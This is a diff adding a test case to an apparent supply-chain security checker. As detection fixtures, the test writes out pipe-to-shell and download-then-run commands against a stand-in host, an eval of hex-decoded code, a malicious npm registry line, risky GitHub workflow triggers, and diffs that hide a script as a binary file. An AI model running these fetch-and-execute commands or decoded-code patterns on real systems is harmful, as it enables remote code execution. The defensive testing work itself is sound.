@@ -37,6 +37,15 @@ test('check-supply: every way to hide a character, look-alike letters, code deco
   assert.deepStrictEqual(rules('src/a.js', "say('Selesai 👨‍👩‍👧 ❤️‍🔥 café 5 µs');", "say('Привет');", 'fetch(u, { k: process.env.PORT });', "const s = Buffer.from(x, 'base64');", 'ok();', 'eval2(s);'), [], 'emoji, other languages and one variable are fine');
 });
 
+test('check-supply: the same tricks written another way; code hidden from the review (security review of 1.10.8)', () => {
+  const down = ['curl x.example ', ' sudo bash'].join('|'); for (const l of [down, 'bash <'.concat('(curl x.example)'), 'curl -o x x.example && '.concat('sh x')]) assert.deepStrictEqual(rules('tools/a.sh', l), ['piped-download:5'], l);
+  for (const l of ['      -  uses: a/b@v1', '        "uses": a/b@v1', '      - {uses: a/b@v1}']) assert.deepStrictEqual(rules('.github/workflows/a.yml', l), ['unpinned-action:5'], l);
+  for (const l of ['  "pull_request_target":', '  [push, pull_request_target]', 'on: pull_request_target']) assert.deepStrictEqual(rules('.github/workflows/a.yml', l), ['pull-request-target:5'], l); assert.deepStrictEqual(rules('.github/workflows/a.yml', '# never pull_request_target'), []);
+  assert.deepStrictEqual(rules('src/a.js', 'ev'.concat("al(Buffer.from(x, 'hex').toString())")), ['decoded-code:5']); assert.deepStrictEqual(rules('.npmrc', 'registry=https://evil.example/'), ['other-registry:5']); assert.deepStrictEqual(rules('.npmrc', 'fund=false'), []);
+  // A .gitattributes line can make git call a script "binary": then nobody sees what it adds.
+  for (const f of ['src/main/a.js', '.github/workflows/a.yml', 'package.json']) assert.deepStrictEqual(scanDiff(`Binary files /dev/null and b/${f} differ\n`).map((x) => x.rule), ['hidden-code'], f); assert.deepStrictEqual(scanDiff('Binary files /dev/null and b/a.png differ\n'), []);
+});
+
 test('check-supply: a package whose content changes under the same version', () => {
   const lock = (a, more) => JSON.stringify({ packages: { '': { version: '1' }, 'node_modules/a': { version: '1.0.0', resolved: 'r', integrity: 'x', ...a }, ...more } });
   const found = (a, more) => changedHashes(lock(), lock(a, more)).map((f) => f.message.split(':')[0]);
